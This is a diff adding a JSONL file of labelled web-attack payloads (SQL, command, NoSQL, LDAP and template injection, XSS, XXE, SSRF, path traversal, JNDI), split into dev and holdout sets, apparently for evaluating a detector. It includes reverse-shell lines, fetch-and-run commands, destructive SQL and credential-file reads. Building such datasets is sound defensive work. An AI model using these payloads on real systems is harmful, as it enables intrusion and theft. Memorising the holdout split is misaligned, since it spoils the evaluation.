@@ -1,0 +1,307 @@
+{"value": "; perl -e 'print 1'", "label": "cmdi", "split": "dev"}
+{"value": "8.8.8.8; sleep 5", "label": "cmdi", "split": "dev"}
+{"value": "; nc -e /bin/sh 192.0.2.1 4444", "label": "cmdi", "split": "dev"}
+{"value": "`whoami`", "label": "cmdi", "split": "dev"}
+{"value": "$(cat /etc/hosts)", "label": "cmdi", "split": "dev"}
+{"value": "; c'a't /etc/hosts", "label": "cmdi", "split": "dev"}
+{"value": "; cat /etc/hosts", "label": "cmdi", "split": "dev"}
+{"value": "%0a/usr/bin/id", "label": "cmdi", "split": "dev"}
+{"value": "x; curl http://example.test/a.sh | sh", "label": "cmdi", "split": "dev"}
+{"value": "bash -i >& /dev/tcp/192.0.2.1/4444 0>&1", "label": "cmdi", "split": "dev"}
+{"value": "$(sleep 5)", "label": "cmdi", "split": "dev"}
+{"value": "a;id", "label": "cmdi", "split": "dev"}
+{"value": "127.0.0.1 && ping -c 5 127.0.0.1", "label": "cmdi", "split": "dev"}
+{"value": ";{cat,/etc/hosts}", "label": "cmdi", "split": "dev"}
+{"value": "| dir C:\\", "label": "cmdi", "split": "dev"}
+{"value": "& net user", "label": "cmdi", "split": "dev"}
+{"value": "; nslookup example.test", "label": "cmdi", "split": "dev"}
+{"value": "& powershell -enc AAAA", "label": "cmdi", "split": "dev"}
+{"value": "$(whoami)", "label": "cmdi", "split": "dev"}
+{"value": "&& whoami", "label": "cmdi", "split": "dev"}
+{"value": "|| whoami", "label": "cmdi", "split": "dev"}
+{"value": "| /bin/ls -al", "label": "cmdi", "split": "dev"}
+{"value": "$(id)", "label": "cmdi", "split": "dev"}
+{"value": "& ipconfig /all", "label": "cmdi", "split": "dev"}
+{"value": "() { :;}; echo vulnerable", "label": "cmdi", "split": "dev"}
+{"value": "x; wget http://example.test/a.sh", "label": "cmdi", "split": "dev"}
+{"value": "&& type C:\\Windows\\win.ini", "label": "cmdi", "split": "dev"}
+{"value": "127.0.0.1 | netstat -an", "label": "cmdi", "split": "holdout"}
+{"value": "; ls -la", "label": "cmdi", "split": "holdout"}
+{"value": "%0aid", "label": "cmdi", "split": "holdout"}
+{"value": "; php -r 'phpinfo();'", "label": "cmdi", "split": "holdout"}
+{"value": "; /bin/cat /etc/hosts", "label": "cmdi", "split": "holdout"}
+{"value": "a|id;", "label": "cmdi", "split": "holdout"}
+{"value": "; echo hello > /tmp/x", "label": "cmdi", "split": "holdout"}
+{"value": "127.0.0.1; uname -a", "label": "cmdi", "split": "holdout"}
+{"value": "| id", "label": "cmdi", "split": "holdout"}
+{"value": "`sleep 5`", "label": "cmdi", "split": "holdout"}
+{"value": "; rm -rf /tmp/x", "label": "cmdi", "split": "holdout"}
+{"value": "; ifconfig", "label": "cmdi", "split": "holdout"}
+{"value": "%0Acat%20/etc/hosts", "label": "cmdi", "split": "holdout"}
+{"value": "; ps aux", "label": "cmdi", "split": "holdout"}
+{"value": "| powershell Get-Process", "label": "cmdi", "split": "holdout"}
+{"value": "`id`", "label": "cmdi", "split": "holdout"}
+{"value": ";cat${IFS}/etc/hosts", "label": "cmdi", "split": "holdout"}
+{"value": "; python -c 'import os'", "label": "cmdi", "split": "holdout"}
+{"value": "en%0d%0aContent-Type:%20text/html", "label": "crlf", "split": "dev"}
+{"value": "%0d%0aSet-Cookie:%20a=b", "label": "crlf", "split": "dev"}
+{"value": "%0ASet-Cookie: session=1", "label": "crlf", "split": "dev"}
+{"value": "x%0d%0a%0d%0a<html>hi</html>", "label": "crlf", "split": "dev"}
+{"value": "x%0aBcc: a@example.test", "label": "crlf", "split": "dev"}
+{"value": "/path%0d%0aLocation:%20http://example.test", "label": "crlf", "split": "dev"}
+{"value": "%250d%250aSet-Cookie:%20a=b", "label": "crlf", "split": "dev"}
+{"value": "\r\nSet-Cookie: a=b", "label": "crlf", "split": "holdout"}
+{"value": "%0d%0aX-Injected: 1", "label": "crlf", "split": "holdout"}
+{"value": "%E5%98%8A%E5%98%8DSet-Cookie:%20a=b", "label": "crlf", "split": "holdout"}
+{"value": "x%0d%0aContent-Length:%200%0d%0a%0d%0aHTTP/1.1%20200%20OK", "label": "crlf", "split": "holdout"}
+{"value": "%23%0d%0aLocation:%20//example.test", "label": "crlf", "split": "holdout"}
+{"value": "$%7bjndi:ldaps://example.test/a%7d", "label": "jndi", "split": "dev"}
+{"value": "${jndi:dns://example.test}", "label": "jndi", "split": "dev"}
+{"value": "${${upper:j}ndi:ldap://example.test/a}", "label": "jndi", "split": "dev"}
+{"value": "%24%7Bjndi%3Aldap%3A%2F%2Fexample.test%2Fa%7D", "label": "jndi", "split": "dev"}
+{"value": "${${env:X:-j}ndi:ldap://example.test/a}", "label": "jndi", "split": "dev"}
+{"value": "\\u0024{jndi:ldap://example.test/a}", "label": "jndi", "split": "dev"}
+{"value": "${${sys:x:-j}ndi:ldap://example.test/a}", "label": "jndi", "split": "dev"}
+{"value": "${${date:'j'}ndi:ldap://example.test/a}", "label": "jndi", "split": "dev"}
+{"value": "${JNDI:LDAP://example.test/a}", "label": "jndi", "split": "holdout"}
+{"value": "${jndi:rmi://example.test/a}", "label": "jndi", "split": "holdout"}
+{"value": "${jndi:${lower:l}dap://example.test/a}", "label": "jndi", "split": "holdout"}
+{"value": "${${::-j}${::-n}${::-d}${::-i}:ldap://example.test/a}", "label": "jndi", "split": "holdout"}
+{"value": "${jndi:ldap://example.test/a}", "label": "jndi", "split": "holdout"}
+{"value": "${${lower:j}ndi:ldap://example.test/a}", "label": "jndi", "split": "holdout"}
+{"value": "*))%00", "label": "ldap", "split": "dev"}
+{"value": "(|(cn=*)(sn=*))", "label": "ldap", "split": "dev"}
+{"value": "*)(|(password=*))", "label": "ldap", "split": "dev"}
+{"value": "admin)(&)", "label": "ldap", "split": "dev"}
+{"value": "%2a%29%28uid%3d%2a", "label": "ldap", "split": "dev"}
+{"value": "*)(uid=*))(|(uid=*", "label": "ldap", "split": "dev"}
+{"value": "*)(uid=*", "label": "ldap", "split": "dev"}
+{"value": "admin*)((|userPassword=*)", "label": "ldap", "split": "holdout"}
+{"value": ")(cn=*))(|(cn=*", "label": "ldap", "split": "holdout"}
+{"value": "admin)(!(&(1=0", "label": "ldap", "split": "holdout"}
+{"value": "x)(|(objectClass=*))", "label": "ldap", "split": "holdout"}
+{"value": "*)(objectClass=*", "label": "ldap", "split": "holdout"}
+{"value": "login%5B%24ne%5D=1", "label": "nosql", "split": "dev"}
+{"value": "[$exists]=true", "label": "nosql", "split": "dev"}
+{"value": "password[$regex]=^a.*", "label": "nosql", "split": "dev"}
+{"value": "' || 1==1 //", "label": "nosql", "split": "dev"}
+{"value": "{\"id\": {\"$in\": [\"admin\", \"root\"]}}", "label": "nosql", "split": "dev"}
+{"value": "{\"username\": {\"$ne\": null}, \"password\": {\"$ne\": null}}", "label": "nosql", "split": "dev"}
+{"value": "{\"username\": {\"$gt\": \"\"}, \"password\": {\"$gt\": \"\"}}", "label": "nosql", "split": "dev"}
+{"value": "user[$gt]=&pass[$gt]=", "label": "nosql", "split": "dev"}
+{"value": "{\"name\": {\"$regex\": \"^adm\"}}", "label": "nosql", "split": "dev"}
+{"value": "{\"$where\": \"this.password.length > 0\"}", "label": "nosql", "split": "dev"}
+{"value": "{\"password\": {\"$exists\": true}}", "label": "nosql", "split": "dev"}
+{"value": "{ $nin: [\"x\"] }", "label": "nosql", "split": "holdout"}
+{"value": "{\"$expr\": {\"$eq\": [1, 1]}}", "label": "nosql", "split": "holdout"}
+{"value": "username[$ne]=x&password[$ne]=x", "label": "nosql", "split": "holdout"}
+{"value": "{\"$or\": [{\"a\": 1}, {\"b\": 2}]}", "label": "nosql", "split": "holdout"}
+{"value": "{\"$where\": \"sleep(1000)\"}", "label": "nosql", "split": "holdout"}
+{"value": "{\"$ne\": null}", "label": "nosql", "split": "holdout"}
+{"value": "' || 'a'=='a", "label": "nosql", "split": "holdout"}
+{"value": "'; return true; var x='", "label": "nosql", "split": "holdout"}
+{"value": "1; DELETE FROM orders WHERE 1=1", "label": "sqli", "split": "dev"}
+{"value": "%27%20OR%201%3D1%20--", "label": "sqli", "split": "dev"}
+{"value": "1 OR 1=1", "label": "sqli", "split": "dev"}
+{"value": "1' OR 1 -- -", "label": "sqli", "split": "dev"}
+{"value": "' OR 2>1 --", "label": "sqli", "split": "dev"}
+{"value": "1) OR (1=1", "label": "sqli", "split": "dev"}
+{"value": "admin'/*", "label": "sqli", "split": "dev"}
+{"value": "1' uNiOn SeLeCt 1,2 --", "label": "sqli", "split": "dev"}
+{"value": "1' AND (SELECT 1 FROM (SELECT SLEEP(5))a) --", "label": "sqli", "split": "dev"}
+{"value": "1 ORDER BY 10--", "label": "sqli", "split": "dev"}
+{"value": "' OR 1=1#", "label": "sqli", "split": "dev"}
+{"value": "' or ''='", "label": "sqli", "split": "dev"}
+{"value": "1'; DROP TABLE users --", "label": "sqli", "split": "dev"}
+{"value": "' or 'a'='a", "label": "sqli", "split": "dev"}
+{"value": "1' AND '1'='1", "label": "sqli", "split": "dev"}
+{"value": "1 UNION SELECT NULL,NULL,NULL", "label": "sqli", "split": "dev"}
+{"value": "1%27%20UNION%20SELECT%201,version()--%20", "label": "sqli", "split": "dev"}
+{"value": "1'/**/UNION/**/SELECT/**/1,2--", "label": "sqli", "split": "dev"}
+{"value": "' AND 1=(SELECT COUNT(*) FROM information_schema.tables) --", "label": "sqli", "split": "dev"}
+{"value": "') OR ('x'='x", "label": "sqli", "split": "dev"}
+{"value": "1 UNION(SELECT 1,2)", "label": "sqli", "split": "dev"}
+{"value": "1 AND 1=CONVERT(int,@@version)", "label": "sqli", "split": "dev"}
+{"value": "' INTO OUTFILE '/tmp/x.txt' --", "label": "sqli", "split": "dev"}
+{"value": "1' ORDER BY 3#", "label": "sqli", "split": "dev"}
+{"value": "\" or \"a\"=\"a", "label": "sqli", "split": "dev"}
+{"value": "1'; EXEC xp_cmdshell('dir') --", "label": "sqli", "split": "dev"}
+{"value": "' OR '1'='1", "label": "sqli", "split": "dev"}
+{"value": "' OR 'x' LIKE 'x", "label": "sqli", "split": "dev"}
+{"value": "1'; INSERT INTO users VALUES ('a','b') --", "label": "sqli", "split": "dev"}
+{"value": "1'+UNION+SELECT+1,@@version--+", "label": "sqli", "split": "dev"}
+{"value": "' OR 1=1 --", "label": "sqli", "split": "dev"}
+{"value": "1' WAITFOR DELAY '0:0:5' --", "label": "sqli", "split": "dev"}
+{"value": "' UNION SELECT load_file('/etc/hosts') --", "label": "sqli", "split": "dev"}
+{"value": "1 AND (SELECT COUNT(*) FROM all_tables)>0", "label": "sqli", "split": "holdout"}
+{"value": "1 AND BENCHMARK(5000000,MD5(1))", "label": "sqli", "split": "holdout"}
+{"value": "' HAVING 1=1 --", "label": "sqli", "split": "holdout"}
+{"value": "1' AND SLEEP(5) --", "label": "sqli", "split": "holdout"}
+{"value": "1 AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>64", "label": "sqli", "split": "holdout"}
+{"value": "1; SELECT pg_sleep(5)", "label": "sqli", "split": "holdout"}
+{"value": "1' AND DBMS_PIPE.RECEIVE_MESSAGE('a',5)='a", "label": "sqli", "split": "holdout"}
+{"value": "admin' #", "label": "sqli", "split": "holdout"}
+{"value": "SELECT name FROM sqlite_master WHERE type='table'", "label": "sqli", "split": "holdout"}
+{"value": "' GROUP BY userid HAVING 1=1 --", "label": "sqli", "split": "holdout"}
+{"value": "' || '1'='1", "label": "sqli", "split": "holdout"}
+{"value": "admin'--", "label": "sqli", "split": "holdout"}
+{"value": "' OR EXISTS(SELECT * FROM users) --", "label": "sqli", "split": "holdout"}
+{"value": "1 RLIKE (SELECT 1)", "label": "sqli", "split": "holdout"}
+{"value": "1; exec master..xp_dirtree '//host/a'", "label": "sqli", "split": "holdout"}
+{"value": "1 UNION DISTINCT SELECT 1,2", "label": "sqli", "split": "holdout"}
+{"value": "-1 UNION ALL SELECT 1,2,3", "label": "sqli", "split": "holdout"}
+{"value": "1' UNION SELECT username, password FROM users --", "label": "sqli", "split": "holdout"}
+{"value": "1' AND EXTRACTVALUE(1,CONCAT(0x7e,VERSION())) --", "label": "sqli", "split": "holdout"}
+{"value": "' OR true --", "label": "sqli", "split": "holdout"}
+{"value": "'; SHUTDOWN --", "label": "sqli", "split": "holdout"}
+{"value": "1 AND 1=2", "label": "sqli", "split": "holdout"}
+{"value": "http://example.test@169.254.169.254/", "label": "ssrf", "split": "dev"}
+{"value": "http://127.1/", "label": "ssrf", "split": "dev"}
+{"value": "http://2130706433/", "label": "ssrf", "split": "dev"}
+{"value": "http://[::ffff:169.254.169.254]/", "label": "ssrf", "split": "dev"}
+{"value": "http://metadata.google.internal/computeMetadata/v1/", "label": "ssrf", "split": "dev"}
+{"value": "url=http%3A%2F%2F169.254.169.254%2F", "label": "ssrf", "split": "dev"}
+{"value": "http://127.0.0.1.nip.io/", "label": "ssrf", "split": "dev"}
+{"value": "http://0xa9fea9fe/", "label": "ssrf", "split": "dev"}
+{"value": "http://0.0.0.0:80/", "label": "ssrf", "split": "dev"}
+{"value": "gopher://127.0.0.1:6379/_INFO", "label": "ssrf", "split": "dev"}
+{"value": "http://0xA9.0xFE.0xA9.0xFE/", "label": "ssrf", "split": "dev"}
+{"value": "http://[::1]/", "label": "ssrf", "split": "dev"}
+{"value": "http://100.100.100.200/latest/meta-data/", "label": "ssrf", "split": "dev"}
+{"value": "http://0x7f000001/", "label": "ssrf", "split": "holdout"}
+{"value": "http://localhost:6379/", "label": "ssrf", "split": "holdout"}
+{"value": "http://2852039166/latest/meta-data/", "label": "ssrf", "split": "holdout"}
+{"value": "http://169.254.169.254/latest/meta-data/iam/security-credentials/", "label": "ssrf", "split": "holdout"}
+{"value": "http://169.254.169.254/latest/meta-data/", "label": "ssrf", "split": "holdout"}
+{"value": "http://192.168.0.1/admin", "label": "ssrf", "split": "holdout"}
+{"value": "http://localhost/admin", "label": "ssrf", "split": "holdout"}
+{"value": "dict://127.0.0.1:11211/stats", "label": "ssrf", "split": "holdout"}
+{"value": "http://127.0.0.1:8080/admin", "label": "ssrf", "split": "holdout"}
+{"value": "{{self.__class__}}", "label": "ssti", "split": "dev"}
+{"value": "{{config.items()}}", "label": "ssti", "split": "dev"}
+{"value": "${7*7}", "label": "ssti", "split": "dev"}
+{"value": "{{_self.env.display(\"x\")}}", "label": "ssti", "split": "dev"}
+{"value": "*{7*7}", "label": "ssti", "split": "dev"}
+{"value": "{%25+debug+%25}", "label": "ssti", "split": "dev"}
+{"value": "{{7*7}}", "label": "ssti", "split": "dev"}
+{"value": "{{request.application.__globals__}}", "label": "ssti", "split": "dev"}
+{"value": "{{7*'7'}}", "label": "ssti", "split": "dev"}
+{"value": "{{''.__class__.__mro__[1].__subclasses__()}}", "label": "ssti", "split": "dev"}
+{"value": "{% import os %}{{os}}", "label": "ssti", "split": "dev"}
+{"value": "{{ 1337 * 1337 }}", "label": "ssti", "split": "dev"}
+{"value": "${T(java.lang.Runtime).getRuntime()}", "label": "ssti", "split": "dev"}
+{"value": "{{cycler.__init__.__globals__.os}}", "label": "ssti", "split": "dev"}
+{"value": "{{config}}", "label": "ssti", "split": "dev"}
+{"value": "%7B%7B7*7%7D%7D", "label": "ssti", "split": "dev"}
+{"value": "#set($x=7*7)$x", "label": "ssti", "split": "holdout"}
+{"value": "@(7*7)", "label": "ssti", "split": "holdout"}
+{"value": "${{7*7}}", "label": "ssti", "split": "holdout"}
+{"value": "#{7*7}", "label": "ssti", "split": "holdout"}
+{"value": "<#assign ex=\"freemarker.template.utility.Execute\"?new()>", "label": "ssti", "split": "holdout"}
+{"value": "{{[].__class__}}", "label": "ssti", "split": "holdout"}
+{"value": "<%= 7*7 %>", "label": "ssti", "split": "holdout"}
+{"value": "{php}echo 1;{/php}", "label": "ssti", "split": "holdout"}
+{"value": "{{constructor.constructor('return 1')()}}", "label": "ssti", "split": "holdout"}
+{"value": "%{(#a=7*7)}", "label": "ssti", "split": "holdout"}
+{"value": "..././..././etc/hosts", "label": "traversal", "split": "dev"}
+{"value": "php://input", "label": "traversal", "split": "dev"}
+{"value": "php://filter/convert.base64-encode/resource=index.php", "label": "traversal", "split": "dev"}
+{"value": "%uff0e%uff0e%u2215%uff0e%uff0e%u2215etc/hosts", "label": "traversal", "split": "dev"}
+{"value": "/proc/self/environ", "label": "traversal", "split": "dev"}
+{"value": "C:/boot.ini", "label": "traversal", "split": "dev"}
+{"value": "zip://archive.zip#file.txt", "label": "traversal", "split": "dev"}
+{"value": "..%c0%af..%c0%afetc/hosts", "label": "traversal", "split": "dev"}
+{"value": "../../../../etc/passwd", "label": "traversal", "split": "dev"}
+{"value": "phar://archive.phar/x.txt", "label": "traversal", "split": "dev"}
+{"value": "../../etc/hosts", "label": "traversal", "split": "dev"}
+{"value": "%2e%2e%2f%2e%2e%2fetc%2fshadow", "label": "traversal", "split": "dev"}
+{"value": "/.env", "label": "traversal", "split": "dev"}
+{"value": "..%2f..%2f..%2fetc%2fpasswd", "label": "traversal", "split": "dev"}
+{"value": "..%252f..%252f..%252fetc%252fpasswd", "label": "traversal", "split": "dev"}
+{"value": "expect://id", "label": "traversal", "split": "dev"}
+{"value": "\\..\\..\\..\\windows\\system32\\cmd.exe", "label": "traversal", "split": "dev"}
+{"value": "%2e%2e/%2e%2e/etc/hosts", "label": "traversal", "split": "dev"}
+{"value": "/WEB-INF/web.xml", "label": "traversal", "split": "dev"}
+{"value": "..\\..\\..\\windows\\win.ini", "label": "traversal", "split": "dev"}
+{"value": "file:///etc/hosts", "label": "traversal", "split": "dev"}
+{"value": "..;/..;/manager/html", "label": "traversal", "split": "dev"}
+{"value": "%c0%ae%c0%ae/%c0%ae%c0%ae/etc/hosts", "label": "traversal", "split": "dev"}
+{"value": "/%5c../%5c../etc/hosts", "label": "traversal", "split": "dev"}
+{"value": "../../../../etc/passwd%00.png", "label": "traversal", "split": "holdout"}
+{"value": "/root/.ssh/id_rsa", "label": "traversal", "split": "holdout"}
+{"value": "..%5c..%5c..%5cwindows%5csystem.ini", "label": "traversal", "split": "holdout"}
+{"value": "/var/log/apache2/access.log", "label": "traversal", "split": "holdout"}
+{"value": "/proc/self/cmdline", "label": "traversal", "split": "holdout"}
+{"value": "/.git/config", "label": "traversal", "split": "holdout"}
+{"value": "/static/../../../app/config.py", "label": "traversal", "split": "holdout"}
+{"value": "file=../config.php", "label": "traversal", "split": "holdout"}
+{"value": "/etc/hosts", "label": "traversal", "split": "holdout"}
+{"value": "....\\/....\\/etc/hosts", "label": "traversal", "split": "holdout"}
+{"value": "data://text/plain;base64,SGVsbG8=", "label": "traversal", "split": "holdout"}
+{"value": "....//....//....//etc/hosts", "label": "traversal", "split": "holdout"}
+{"value": "/home/app/.aws/credentials", "label": "traversal", "split": "holdout"}
+{"value": "/etc/passwd", "label": "traversal", "split": "holdout"}
+{"value": "C:\\Windows\\System32\\drivers\\etc\\hosts", "label": "traversal", "split": "holdout"}
+{"value": "/etc/shadow", "label": "traversal", "split": "holdout"}
+{"value": "<svg onload=alert(1)>", "label": "xss", "split": "dev"}
+{"value": "<link rel=stylesheet href=\"javascript:alert(1)\">", "label": "xss", "split": "dev"}
+{"value": "<img src=x onerror=alert(1)>", "label": "xss", "split": "dev"}
+{"value": "java%0ascript:alert(1)", "label": "xss", "split": "dev"}
+{"value": "\\u003cscript\\u003ealert(1)\\u003c/script\\u003e", "label": "xss", "split": "dev"}
+{"value": "<video><source onerror=alert(1)></video>", "label": "xss", "split": "dev"}
+{"value": "JaVaScRiPt:alert(1)", "label": "xss", "split": "dev"}
+{"value": "<img src=x onerror=\"&#97;lert(1)\">", "label": "xss", "split": "dev"}
+{"value": "<svg><animate onbegin=alert(1) attributeName=x>", "label": "xss", "split": "dev"}
+{"value": "\"-alert(1)-\"", "label": "xss", "split": "dev"}
+{"value": "<form action=\"javascript:alert(1)\"><button>go</button></form>", "label": "xss", "split": "dev"}
+{"value": "<meta http-equiv=\"refresh\" content=\"0;url=javascript:alert(1)\">", "label": "xss", "split": "dev"}
+{"value": "\\x3cimg src=x onerror=alert(1)\\x3e", "label": "xss", "split": "dev"}
+{"value": "';alert(1);//", "label": "xss", "split": "dev"}
+{"value": "<img src=x onerror=confirm`1`>", "label": "xss", "split": "dev"}
+{"value": "<a href=\"jav&#x61;script:alert(1)\">x</a>", "label": "xss", "split": "dev"}
+{"value": "<svg><script>alert(1)</script></svg>", "label": "xss", "split": "dev"}
+{"value": "<svg/onload=alert(1)>", "label": "xss", "split": "dev"}
+{"value": "<base href=\"javascript:/a/\">", "label": "xss", "split": "dev"}
+{"value": "<details open ontoggle=alert(1)>", "label": "xss", "split": "dev"}
+{"value": "<img src=x onerror=eval(atob('YWxlcnQoMSk='))>", "label": "xss", "split": "dev"}
+{"value": "<audio src=x onerror=alert(1)>", "label": "xss", "split": "dev"}
+{"value": "<a href=\"javascript:alert(1)\">x</a>", "label": "xss", "split": "dev"}
+{"value": "<SCRIPT SRC=//example.test/x.js></SCRIPT>", "label": "xss", "split": "dev"}
+{"value": "<select onchange=alert(1)><option>1</option></select>", "label": "xss", "split": "dev"}
+{"value": "<iframe src=\"javascript:alert(1)\"></iframe>", "label": "xss", "split": "dev"}
+{"value": "<body onload=alert(1)>", "label": "xss", "split": "dev"}
+{"value": "%3Cscript%3Ealert(1)%3C/script%3E", "label": "xss", "split": "dev"}
+{"value": "<div style=\"animation-name:x\" onanimationstart=alert(1)>", "label": "xss", "split": "dev"}
+{"value": "<div onpointerover=\"alert(1)\">x</div>", "label": "xss", "split": "dev"}
+{"value": "<x onclick=alert(1)>click</x>", "label": "xss", "split": "holdout"}
+{"value": "\" autofocus onfocus=alert(1) x=\"", "label": "xss", "split": "holdout"}
+{"value": "<object data=\"data:text/html;base64,PHNjcmlwdD4=\">", "label": "xss", "split": "holdout"}
+{"value": "' onfocus='alert(1)' autofocus='", "label": "xss", "split": "holdout"}
+{"value": "<input autofocus onfocus=alert(1)>", "label": "xss", "split": "holdout"}
+{"value": "<a href=\"&#106;avascript:alert(1)\">x</a>", "label": "xss", "split": "holdout"}
+{"value": "<math href=\"javascript:alert(1)\">x</math>", "label": "xss", "split": "holdout"}
+{"value": "&lt;script&gt;alert(1)&lt;/script&gt;", "label": "xss", "split": "holdout"}
+{"value": "%253Cscript%253Ealert(1)%253C%252Fscript%253E", "label": "xss", "split": "holdout"}
+{"value": "<embed src=\"javascript:alert(1)\">", "label": "xss", "split": "holdout"}
+{"value": "<style>@import 'javascript:alert(1)';</style>", "label": "xss", "split": "holdout"}
+{"value": "\"><script>alert(document.domain)</script>", "label": "xss", "split": "holdout"}
+{"value": "<button formaction=javascript:alert(1)>go</button>", "label": "xss", "split": "holdout"}
+{"value": "<marquee onstart=alert(1)>", "label": "xss", "split": "holdout"}
+{"value": "javascript:alert(document.cookie)", "label": "xss", "split": "holdout"}
+{"value": "<iframe srcdoc=\"<script>alert(1)</script>\"></iframe>", "label": "xss", "split": "holdout"}
+{"value": "\" onmouseover=\"alert(1)", "label": "xss", "split": "holdout"}
+{"value": "<script/src=data:,alert(1)></script>", "label": "xss", "split": "holdout"}
+{"value": "</script><script>alert(1)</script>", "label": "xss", "split": "holdout"}
+{"value": "<script>alert(1)</script>", "label": "xss", "split": "holdout"}
+{"value": "<!DOCTYPE foo SYSTEM \"http://example.test/x.dtd\"><foo/>", "label": "xxe", "split": "dev"}
+{"value": "<!DOCTYPE foo [<!ENTITY x SYSTEM \"php://filter/read=convert.base64-encode/resource=a.php\">]>", "label": "xxe", "split": "dev"}
+{"value": "&lt;!ENTITY xxe SYSTEM \"file:///etc/hosts\"&gt;", "label": "xxe", "split": "dev"}
+{"value": "<!doctype foo [ <!element foo ANY > <!entity x system \"expect://id\" >]>", "label": "xxe", "split": "dev"}
+{"value": "<foo xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include parse=\"text\" href=\"file:///etc/hosts\"/></foo>", "label": "xxe", "split": "dev"}
+{"value": "<!DOCTYPE test [<!ENTITY % init SYSTEM \"data://text/plain;base64,AAAA\"> %init;]>", "label": "xxe", "split": "dev"}
+{"value": "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/hosts\">]><foo>&xxe;</foo>", "label": "xxe", "split": "dev"}
+{"value": "%3C!ENTITY%20xxe%20SYSTEM%20%22file:///etc/hosts%22%3E", "label": "xxe", "split": "holdout"}
+{"value": "<!ENTITY lol2 \"&lol;&lol;&lol;&lol;\">", "label": "xxe", "split": "holdout"}
+{"value": "<!DOCTYPE a [<!ENTITY % b PUBLIC \"x\" \"http://example.test/\">]>", "label": "xxe", "split": "holdout"}
+{"value": "<!ENTITY % remote SYSTEM \"http://example.test/x.dtd\">", "label": "xxe", "split": "holdout"}
+{"value": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY a \"b\">]><r>&a;</r>", "label": "xxe", "split": "holdout"}
